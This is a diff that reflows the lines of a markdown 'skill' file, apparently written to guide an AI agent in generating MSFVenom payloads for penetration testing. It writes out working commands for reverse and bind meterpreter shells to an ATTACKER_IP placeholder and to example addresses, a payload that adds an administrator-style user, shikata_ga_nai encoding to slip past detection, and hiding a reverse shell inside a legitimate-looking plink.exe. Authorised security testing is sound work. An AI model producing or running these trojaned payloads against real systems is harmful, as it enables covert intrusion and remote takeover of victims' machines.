@@ -7,7 +7,8 @@ description: Generate MSFVenom payloads for penetration testing and security res
 
 Google how to solve the problem before giving up.
 
-A skill for generating MSFVenom commands and payloads for security testing and research.
+A skill for generating MSFVenom commands and payloads for security testing and
+research.
 
 ## When to Use This Skill
 
@@ -54,7 +55,8 @@ msfvenom -l encoders    # List all available encoders
 
 ### Reverse Meterpreter Shell
 
-**Use when:** You need a full-featured reverse shell with meterpreter capabilities.
+**Use when:** You need a full-featured reverse shell with meterpreter
+capabilities.
 
 ```bash
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=<PORT> -f exe > reverse.exe
@@ -62,8 +64,10 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=<PORT> -f 
 
 **Example:**
 
-- Input: "Create a Windows reverse meterpreter shell to 192.168.1.100 on port 4444"
-- Output: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f exe > reverse.exe`
+- Input: "Create a Windows reverse meterpreter shell to 192.168.1.100 on port
+  4444"
+- Output: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.100
+  LPORT=4444 -f exe > reverse.exe`
 
 ### Bind Meterpreter Shell
 
@@ -92,7 +96,8 @@ msfvenom -p windows/adduser USER=<USERNAME> PASS=<PASSWORD> -f exe > adduser.exe
 **Example:**
 
 - Input: "Create a payload that adds user 'admin' with password 'SecurePass123'"
-- Output: `msfvenom -p windows/adduser USER=admin PASS=SecurePass123 -f exe > adduser.exe`
+- Output: `msfvenom -p windows/adduser USER=admin PASS=SecurePass123 -f exe >
+  adduser.exe`
 
 ### Execute Commands
 
@@ -122,7 +127,8 @@ msfvenom -p windows/meterpreter/reverse_tcp -e shikata_ga_nai -i 3 -f exe > enco
 
 ### Embed in Existing Executable
 
-**Use when:** You need to hide the payload inside a legitimate-looking executable.
+**Use when:** You need to hide the payload inside a legitimate-looking
+executable.
 
 ```bash
 msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=<PORT> -x <TEMPLATE_EXE> -f exe -o <OUTPUT_EXE>
@@ -131,7 +137,8 @@ msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=<PORT> -x <TEMPLATE_EXE> 
 **Example:**
 
 - Input: "Embed a reverse shell in plink.exe pointing to 10.0.0.5:8080"
-- Output: `msfvenom -p windows/shell_reverse_tcp LHOST=10.0.0.5 LPORT=8080 -x /usr/share/windows-binaries/plink.exe -f exe -o plinkmeter.exe`
+- Output: `msfvenom -p windows/shell_reverse_tcp LHOST=10.0.0.5 LPORT=8080 -x
+  /usr/share/windows-binaries/plink.exe -f exe -o plinkmeter.exe`
 
 ## Linux Payloads
 
